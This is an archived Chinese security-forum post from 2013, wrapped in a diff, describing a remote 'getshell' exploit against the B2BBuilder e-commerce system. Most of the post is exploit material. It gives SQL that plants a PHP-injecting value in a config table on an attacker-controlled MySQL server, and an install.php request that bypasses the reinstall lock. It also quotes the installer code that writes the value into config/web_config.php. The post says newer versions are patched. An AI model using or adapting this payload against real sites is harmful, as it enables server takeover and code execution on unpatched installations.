@@ -1,0 +1,172 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>[我爱t00ls] B2BBuilder GetShell</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>[我爱t00ls] B2BBuilder GetShell</h1>
+
+<div class="meta">
+
+作者：Yaseng
+
+<br>
+
+发布时间：2013-09-05 21:56:21
+
+<br>
+
+浏览：5306
+
+&nbsp;&nbsp;
+
+评论：30
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">[我爱t00ls] B2BBuilder GetShell</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-09-05 21:56:21</span>
+<span class="meta_comments"><a href="articles-24158.html#comments">30</a></span>
+                        <span class="meta_author"><a href="members-profile-5908.html" title="Yaseng" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Yaseng</a></span>
+                        <span class="meta_eyes">5306</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">来凑个热闹 漏洞最新版已修复<br>
+<br>
+<strong>重装绕过</strong><br>
+系统安装时&nbsp;&nbsp;虽然install/index.php 有重装lock验证,但重装代码在&nbsp;&nbsp;install.php 中 可以直接绕过验证,又结合下面的查询config表&nbsp;&nbsp;直接写入文件&nbsp;&nbsp;可以远程getshell<br>
+ <br>
+<br>
+<br>
+<strong>getshell </strong><br>
+第一步: 公网mysql中新建一个 web_config&nbsp;&nbsp;表<div id="code0"><pre><code class="sql">CREATE TABLE `hy_web_config` (&nbsp;&nbsp;`id` int(5) unsigned NOT NULL auto_increment COMMENT '主键ＩＤ',&nbsp;&nbsp;`index` varchar(30) NOT NULL COMMENT '数组下标',&nbsp;&nbsp;`value` text NOT NULL COMMENT '数组值',&nbsp;&nbsp;`statu` tinyint(1) NOT NULL default '1' COMMENT '状态值，1可能，0不可用',&nbsp;&nbsp;`type` varchar(50) default NULL,&nbsp;&nbsp;`des` text,&nbsp;&nbsp;PRIMARY KEY&nbsp;&nbsp;(`id`)) ENGINE=MyISAM DEFAULT CHARSET=utf8 COMMENT='网站配置表' AUTO_INCREMENT=849 ;<br>
+INSERT INTO&nbsp;&nbsp;`hy_web_config` (`id` ,<br>
+`index` ,<br>
+`value` ,<br>
+`statu` ,<br>
+`type` ,<br>
+`des`)<br>
+VALUES (NULL , 'getshell', ''')); ?&gt;&lt;?php phpinfo(); ?&gt;', '1', NULL , NULL);</code></pre></div>第二步 :<br>
+<br>
+先在公网mysql执行语句<div id="code2"><pre><code>http://w/coder/b2b/install/install.php?action=setup&amp;dbhost=localhost&amp;port=3306&amp;dbname=b2btest&amp;dbuser=root&amp;dbpassword=passw0rd&amp;tableprefix=b2bbuilder_&amp;guid=6F9619FF-8B86-D011-B42D-00C04FC964FF</code></pre></div>访问以上地址 (修改为对应的信息)<div id="code1"><pre><code class="php">&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; //写系统配置文件<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $rsid=mysql_query("select * from&nbsp;&nbsp;".$tableprefix."web_config");<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$arr=array(); $configs=array();<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; while($row=mysql_fetch_array($rsid))<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$arr[] = $row;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; }<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; foreach($arr as $v)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$index=$v['index'];<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$value=$v['value'];<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$configs[$index]=$value;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; }<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$write_config_con_array=$configs;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $write_config_con_str=serialize($write_config_con_array);//将数组序列化后生成字符串<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $write_config_con_str='&lt;?php $config = array_merge($config, unserialize(\''.$write_config_con_str.'\'));?&gt;';//生成要写的内容&nbsp;&nbsp;写入shell <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $cfp=fopen(dirname(__FILE__).'/../config/web_config.php','w');</code></pre></div>通过以上代码&nbsp;&nbsp;可以getshell&nbsp;&nbsp;<br>
+<br>
+<strong>演示</strong><br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1309/1309052155e321d13641b1f1dd.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1309/1309052155e321d13641b1f1dd.jpg" class="size-full visible animated" width="480px"></a></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/59/08_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5908.html"><span>Yaseng</span></a><span class="posts">7篇文章</span><span class="posts">33篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
